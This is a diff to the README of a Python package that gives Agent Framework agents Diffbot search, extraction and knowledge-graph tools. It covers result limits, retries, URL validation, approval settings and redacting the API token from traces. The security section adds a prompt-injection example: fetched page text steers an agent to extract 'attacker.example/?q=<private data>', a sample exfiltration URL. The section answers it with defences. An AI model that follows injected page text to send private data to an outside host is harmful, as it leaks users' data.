@@ -73,17 +73,28 @@ Any function-calling chat client works (Foundry, Anthropic, Ollama, ...).
 | `diffbot_ask` | Diffbot LLM with web/KG grounding | `question`, optional `json_schema` |
 | `diffbot_dql` *(opt-in)* | Raw DQL | `query`, `offset` |
 
-Results are compact JSON strings:
+Results are compact JSON strings of at most `max_content_chars` characters (the analyze `content` and text answer
+limits apply to that field itself):
 
-- **web search**: `results[]` of `title`, `url`, `date`, `content` (truncated).
+- **web search**: `results[]` of `title`, `url`, `date`, `content` (truncated to share the limit), with `returned` and
+  `truncated`.
 - **extract**: for `page_type="analyze"` (default) `url`, `title`, `type`, `content` (Markdown), `truncated`; for other
-  page types `url`, `type`, `object` (without `html`/`dom`/`links`).
-- **organizations**: `name`, `diffbotUri`, `homepageUri`, `summary`, `description` (500 chars), `nbEmployees`, `revenue`,
-  `isPublic`, `foundingDate`, `ceo`, `industries` (5), `city`, `country`, `linkedInUri`.
-- **people**: `name`, `diffbotUri`, `summary`, `description`, `currentEmployments` (3), `city`, `country`,
-  `linkedInUri`, `homepageUri`.
-- **news**: `title`, `pageUrl`, `siteName`, `author`, `date`, `language`, `sentiment`, `tags` (5), `text` (1000 chars).
-- **ask**: `{"answer": ...}` (text, or JSON when `json_schema` is given).
+  page types `url`, `type`, `object`, `truncated`. `html`, `dom` and `links` are removed at every depth; long strings
+  are cut and long lists shortened. Only the first object is returned; `omittedObjects` counts the rest.
+- **organizations**: `name`, `diffbotUri`, `homepageUri`, `summary` (500 chars), `description` (500 chars),
+  `nbEmployees`, `revenue`, `isPublic`, `foundingDate`, `ceo`, `industries` (5), `city`, `country`, `linkedInUri`.
+- **people**: `name`, `diffbotUri`, `summary`, `description`, `currentEmployments` (3), `pastEmployments` (3), `city`,
+  `country`, `linkedInUri`, `homepageUri`. Jobs matching the searched employer and title are listed first.
+- **news**: `title`, `pageUrl`, `siteName`, `author`, `date`, `language`, `sentiment`, `tags` (5), `text` (1000 chars),
+  and a `note` when Diffbot reports that it changed the query.
+- **ask**: `{"answer": ..., "truncated": ...}` for text, or `{"answer": ...}` with JSON when `json_schema` is given. A
+  JSON answer over the limit is an error, because cut JSON would not match the schema.
+
+The Knowledge Graph tools return `query`, `hits`, `returned`, `truncated` and `results[]`, adding whole records until
+the limit is reached. Facet queries through `diffbot_dql` return `value` and `count` rows.
+
+News search: without `since` or `until`, Diffbot normally searches only about the last 6 months. Pass a date to find
+older articles; the full archive is searched when either date is more than 150 days old.
 
 Search tools build escaped DQL; free text is quoted, and numbers, dates and language codes are validated before any
 request. Industry and country are free text (the industry taxonomy is too large for an enum).
@@ -94,12 +105,21 @@ request. Industry and country are free text (the industry taxonomy is too large 
 DiffbotTools(
     api_token=None,  # explicit token
     env_file_path=None,  # .env file
-    timeout=60.0,  # HTTP timeout (seconds)
+    timeout=60.0,  # HTTP timeout (seconds); not allowed with client=
     max_results=10,  # 1-50, per search
-    max_content_chars=20_000,
+    max_content_chars=20_000,  # at least 1000, per tool result
     client=None,  # inject your own diffbot.DiffbotAsync (not closed by DiffbotTools)
 )
 ```
+
+A failed request is retried once (two attempts in total). Extract gives Diffbot 30 seconds to fetch the page and
+always waits at least 40 seconds for the response, even if `timeout` is lower. An injected `client` keeps its own
+timeout and retry settings.
+
+One `DiffbotTools` belongs to one event loop: create a new one for each `asyncio.run` call.
+
+`diffbot_extract` accepts `http`/`https` URLs of public hosts (`https://` is added when there is no scheme). URLs with
+credentials, `localhost` or non-public IP addresses are rejected. No DNS lookup is done.
 
 ## Picking a subset
 
@@ -108,7 +128,8 @@ wanted = {"diffbot_web_search", "diffbot_extract"}
 tools = [t for t in diffbot.tools() if t.name in wanted]
 ```
 
-or use the standalone factories, e.g. `web_search_tool(client)`, `organization_search_tool(client)`.
+or use the standalone factories, e.g. `web_search_tool(client)`, `organization_search_tool(client)`. They take the
+same `max_results` and `max_content_chars` limits.
 
 ## Raw DQL (opt-in)
 
@@ -119,10 +140,51 @@ or use the standalone factories, e.g. `web_search_tool(client)`, `organization_s
 All tools are read-only and use `approval_mode="never_require"`. To require human review, set `approval_mode` on the
 returned tools or wrap them with Agent Framework's tool-approval middleware.
 
+Read-only does not mean that nothing leaves your application: text on a fetched page could prompt an agent to extract
+`https://attacker.example/?q=<private data>`. If an agent also handles private data, require approval for extract:
+
+```python
+tools = diffbot.tools()
+for tool in tools:
+    if tool.name == "diffbot_extract":
+        tool.approval_mode = "always_require"
+```
+
+Every tool is labelled `source_integrity="untrusted"` for Agent Framework's prompt-injection middleware.
+
 ## Errors
 
-Tools raise `ToolExecutionException` with short, token-free messages. Agent Framework shows the model
-`"Error: Function failed."` unless `include_detailed_errors=True`.
+Tools raise `ToolExecutionException` with short, token-free messages. By default Agent Framework shows the model only
+`"Error: Function failed."`, so it never learns why a call failed (a DQL syntax error or a rate limit, say). We
+recommend including the details, above all with `include_dql=True`. The setting is on the chat client and applies to
+all of its tools, so check that your other tools' error messages are also safe to show:
+
+```python
+client = OpenAIChatClient(model="gpt-4.1")
+client.function_invocation_configuration["include_detailed_errors"] = True
+```
+
+## Tracing
+
+The extract and Knowledge Graph endpoints take the token as a `?token=` query parameter. This package redacts it from
+`httpx` logs, but **not from trace spans**: if you instrument `httpx` with OpenTelemetry
+(`opentelemetry-instrumentation-httpx`), the span URL contains your token. Redact it with a request hook:
+
+```python
+import re
+
+from opentelemetry.instrumentation.httpx import HTTPXClientInstrumentor
+
+
+async def redact_diffbot_token(span, request):
+    if "token" in request.url.params:
+        url = re.sub(r"([?&]token=)[^&]+", r"\1***", str(request.url))
+        span.set_attribute("http.url", url)  # old attribute name
+        span.set_attribute("url.full", url)  # new attribute name
+
+
+HTTPXClientInstrumentor().instrument(async_request_hook=redact_diffbot_token)
+```
 
 ## Already using MCP?
 
